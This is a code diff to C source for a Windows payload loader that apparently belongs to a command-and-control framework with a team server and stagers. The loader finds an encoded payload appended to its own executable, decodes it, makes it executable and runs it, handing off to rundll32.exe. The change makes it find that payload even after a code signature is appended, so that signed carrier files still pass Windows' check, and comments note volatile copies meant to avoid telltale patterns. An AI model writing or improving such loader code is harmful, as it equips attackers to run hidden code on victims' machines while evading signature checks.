@@ -5,10 +5,12 @@
  *
  *     the image as linked here | pad | the payload, encoded | pad | 28 bytes
  *
- * and touches nothing in the image. The 28 bytes at the end, little-endian:
- * magic (4, this variant's), version (2), kind (2), length (4), key (4), the
- * payload's offset in the file (8), the encoded payload's bytes added up (4).
- * The shell opens its own file, reads the
+ * and touches nothing in the image. The 28 bytes, little-endian: magic (4,
+ * this variant's), version (2), kind (2), length (4), key (4), the payload's
+ * offset in the file (8), the encoded payload's bytes added up (4). They are
+ * the last bytes of the file as it is written, and the shell looks for them
+ * from the end backwards: what is signed afterwards has a code signature
+ * behind them (SHL_BEHIND). The shell opens its own file, finds the
  * record, takes the payload out, decodes it, makes it executable and calls its
  * first byte - the way every launcher of ours starts a stager: no argument that
  * means anything, and what it returns is the exit code. A stager does not
@@ -52,9 +54,9 @@
  * initializer, no memcpy, the copies go through volatile bytes.
  *
  * What the shell ends with when it did not get to the payload: 0xE011 the file
- * has no record of this variant's at its end (another kind, another magic -
- * an image with nothing behind it reads its own last bytes as one), 0xE012 the
- * record points outside the file or past the limit, 0xE013 no memory, no
+ * has no record of this variant's in its last bytes (another kind, another
+ * magic - an image with nothing behind it is one), 0xE012 the record points
+ * outside the file, past the limit or behind itself, 0xE013 no memory, no
  * protection or no thread, 0xE014 the file could not be opened or read, or is
  * shorter than a record, 0xE015 the handoff to rundll32.exe failed, 0xE016
  * what lies where the record points does not add up to what was written (the
@@ -82,6 +84,17 @@ typedef unsigned long long QWORD;
 /* what a payload may be long: 16 MB, what a stager's stage buffer holds
  * (stagers/stager.h). A limit for sanity - no stager comes near it */
 #define SHL_CAP 0x1000000
+/* how far back from the end of the file the record is looked for. The team
+ * server writes it last; what puts bytes behind it afterwards is a code
+ * signature - the team server's own signer (jsign) and signtool append theirs
+ * at the end of the file, 3-12 KB. Measured 2026-12-09 (_re/shl_signcheck.py):
+ * a file signed as it is kept a signature Windows accepts, and the shell of
+ * the first build, which read the last 28 bytes and nothing else, refused it
+ * (0xE011); jsign's signature with one certificate and no time stamp was
+ * 7,296-7,298 bytes. A signature put in front of the payload and the record
+ * instead made Windows say the file was not signed: the end is the only place
+ * it takes. */
+#define SHL_BEHIND 0x10000
 
 /* what the seeds are to each other (the table at the top) */
 #define SHL_CODEC (SHL_SEED & 3)
@@ -158,15 +171,47 @@ static HMODULE g_self;
 static HANDLE g_thread;   /* the payload's thread, once there is one */
 static DWORD g_state;     /* 0: none started, 1: the thread is being made or runs, 2: it could not be made */
 
-static DWORD shl_check(const SHL_RECORD *r, QWORD size)
+/* the room the record leaves: the payload lies before the record, is not
+ * nothing and not past the limit. `until` is where the record starts in the
+ * file. (The sum is taken without an overflow: an offset near 2^64 added to a
+ * length would wrap and pass a check written the other way.) */
+static DWORD shl_check(const SHL_RECORD *r, QWORD until)
 {
-    if (r->version != SHL_VERSION || r->magic != SHL_MAGIC || r->kind != SHL_KIND)
-        return SHL_NO_RECORD;
     if (r->length == 0 || r->length > SHL_CAP)
         return SHL_NO_ROOM;
-    if (r->offset >= size || r->offset + r->length > size - sizeof(SHL_RECORD))
+    if (r->offset >= until || r->length > until - r->offset)
         return SHL_NO_ROOM;
     return 0;
+}
+
+/* little-endian reads of bytes that may lie anywhere: through volatile, no
+ * cast of an unaligned place to a wider type */
+static WORD shl_u16(const unsigned char *at)
+{
+    return (WORD)(at[0] | (at[1] << 8));
+}
+
+static DWORD shl_u32(const unsigned char *at)
+{
+    return (DWORD)at[0] | ((DWORD)at[1] << 8) | ((DWORD)at[2] << 16) | ((DWORD)at[3] << 24);
+}
+
+/* where in the file's last `n` bytes the record of this shell is: the last
+ * place first, then backwards - what was signed afterwards lies behind it.
+ * A place is the record when its magic, version and kind are this shell's;
+ * what it says about the payload is shl_check's. -> the offset in `tail`, or
+ * (DWORD)-1 */
+static DWORD shl_find(const unsigned char *tail, DWORD n)
+{
+    DWORD back;
+
+    for (back = 0; back + sizeof(SHL_RECORD) <= n; back++) {
+        const unsigned char *at = tail + (n - sizeof(SHL_RECORD) - back);
+
+        if (shl_u32(at) == SHL_MAGIC && shl_u16(at + 4) == SHL_VERSION && shl_u16(at + 6) == SHL_KIND)
+            return n - sizeof(SHL_RECORD) - back;
+    }
+    return (DWORD)-1;
 }
 
 /* the encoded bytes, added up: what the record's last field carries */
@@ -205,17 +250,21 @@ static void shl_decode(unsigned char *payload, DWORD length, DWORD key)
 }
 
 /* the payload out of our own file: allocated and decoded, writable; *length
- * and *why are the payload's size and the code to end with when there is none */
+ * and *why are the payload's size and the code to end with when there is none.
+ * The record is found in the last SHL_BEHIND bytes of the file (shl_find) - in
+ * a mapping of it, or in a scratch buffer read for that - and the payload is
+ * read from where the record says. */
 static unsigned char *shl_load(DWORD *length, DWORD *why)
 {
     SHL_CHAR path[MAX_PATH + 8];
     HANDLE file, map;
     LARGE_INTEGER size;
     SHL_RECORD r;
-    unsigned char *payload;
+    unsigned char *payload, *scratch;
     const unsigned char *view;
-    DWORD problem;
-    QWORD total;
+    DWORD problem, n, here, i;
+    QWORD total, until;
+    volatile unsigned char *into;
 
     *why = SHL_NO_FILE;
     *length = 0;
@@ -228,80 +277,92 @@ static unsigned char *shl_load(DWORD *length, DWORD *why)
     payload = NULL;
     map = NULL;
     view = NULL;
+    scratch = NULL;
     if (!GetFileSizeEx(file, &size))
         goto done;
     total = (QWORD)size.QuadPart;
     if (total <= sizeof(SHL_RECORD))
         goto done;
+    n = total < SHL_BEHIND ? (DWORD)total : (DWORD)SHL_BEHIND;
+    here = (DWORD)-1;
 #if SHL_MAPPED
-    {
-        volatile unsigned char *into;
-        DWORD i;
-
-        map = SHL_MapFile(file, NULL, PAGE_READONLY, 0, 0, NULL);
-        view = map ? (const unsigned char *)MapViewOfFile(map, FILE_MAP_READ, 0, 0, 0) : NULL;
-        if (!view)
-            goto done;
-        into = (volatile unsigned char *)&r;
-        for (i = 0; i < sizeof(SHL_RECORD); i++)
-            into[i] = view[total - sizeof(SHL_RECORD) + i];
-        problem = shl_check(&r, total);
-        if (problem) {
-            *why = problem;
-            goto done;
-        }
-        if (shl_sum(view + (SIZE_T)r.offset, r.length) != r.sum) {
-            *why = SHL_BAD_PAYLOAD;
-            goto done;
-        }
-        payload = (unsigned char *)VirtualAlloc(NULL, r.length, MEM_RESERVE | MEM_COMMIT, PAGE_READWRITE);
-        if (!payload) {
-            *why = SHL_NO_MAKE;
-            goto done;
-        }
-        into = (volatile unsigned char *)payload;
-        for (i = 0; i < r.length; i++)
-            into[i] = view[(SIZE_T)r.offset + i];
+    map = SHL_MapFile(file, NULL, PAGE_READONLY, 0, 0, NULL);
+    view = map ? (const unsigned char *)MapViewOfFile(map, FILE_MAP_READ, 0, 0, 0) : NULL;
+    if (!view)
+        goto done;
+    here = shl_find(view + (SIZE_T)(total - n), n);
+    if (here == (DWORD)-1) {
+        *why = SHL_NO_RECORD;
+        goto done;
     }
+    into = (volatile unsigned char *)&r;
+    for (i = 0; i < sizeof(SHL_RECORD); i++)
+        into[i] = view[(SIZE_T)(total - n + here) + i];
 #else
     {
         LARGE_INTEGER at;
         DWORD got;
 
-        at.QuadPart = (LONGLONG)(total - sizeof(SHL_RECORD));
-        got = 0;
-        if (!SetFilePointerEx(file, at, NULL, FILE_BEGIN) || !ReadFile(file, &r, sizeof(SHL_RECORD), &got, NULL)
-            || got != sizeof(SHL_RECORD))
-            goto done;
-        problem = shl_check(&r, total);
-        if (problem) {
-            *why = problem;
-            goto done;
-        }
-        payload = (unsigned char *)VirtualAlloc(NULL, r.length, MEM_RESERVE | MEM_COMMIT, PAGE_READWRITE);
-        if (!payload) {
+        scratch = (unsigned char *)VirtualAlloc(NULL, n, MEM_RESERVE | MEM_COMMIT, PAGE_READWRITE);
+        if (!scratch) {
             *why = SHL_NO_MAKE;
             goto done;
         }
-        at.QuadPart = (LONGLONG)r.offset;
+        at.QuadPart = (LONGLONG)(total - n);
         got = 0;
-        if (!SetFilePointerEx(file, at, NULL, FILE_BEGIN) || !ReadFile(file, payload, r.length, &got, NULL)
-            || got != r.length) {
-            VirtualFree(payload, 0, MEM_RELEASE);
-            payload = NULL;
+        if (!SetFilePointerEx(file, at, NULL, FILE_BEGIN) || !ReadFile(file, scratch, n, &got, NULL) || got != n)
+            goto done;
+        here = shl_find(scratch, n);
+        if (here == (DWORD)-1) {
+            *why = SHL_NO_RECORD;
             goto done;
         }
-        if (shl_sum(payload, r.length) != r.sum) {
+        into = (volatile unsigned char *)&r;
+        for (i = 0; i < sizeof(SHL_RECORD); i++)
+            into[i] = scratch[here + i];
+    }
+#endif
+    /* the payload lies before the record, wherever behind the end the record is */
+    until = (QWORD)(total - n) + here;
+    problem = shl_check(&r, until);
+    if (problem) {
+        *why = problem;
+        goto done;
+    }
+    payload = (unsigned char *)VirtualAlloc(NULL, r.length, MEM_RESERVE | MEM_COMMIT, PAGE_READWRITE);
+    if (!payload) {
+        *why = SHL_NO_MAKE;
+        goto done;
+    }
+    into = (volatile unsigned char *)payload;
+#if SHL_MAPPED
+    for (i = 0; i < r.length; i++)
+        into[i] = view[(SIZE_T)r.offset + i];
+#else
+    {
+        LARGE_INTEGER at;
+        DWORD got;
+
+        at.QuadPart = (LONGLONG)r.offset;
+        got = 0;
+        if (!SetFilePointerEx(file, at, NULL, FILE_BEGIN) || !ReadFile(file, payload, r.length, &got, NULL) || got != r.length) {
             VirtualFree(payload, 0, MEM_RELEASE);
             payload = NULL;
-            *why = SHL_BAD_PAYLOAD;
             goto done;
         }
     }
 #endif
+    if (shl_sum(payload, r.length) != r.sum) {
+        VirtualFree(payload, 0, MEM_RELEASE);
+        payload = NULL;
+        *why = SHL_BAD_PAYLOAD;
+        goto done;
+    }
     *length = r.length;
     shl_decode(payload, r.length, r.key);
 done:
+    if (scratch)
+        VirtualFree(scratch, 0, MEM_RELEASE);
     CloseHandle(file);
     if (map) {
         if (view)
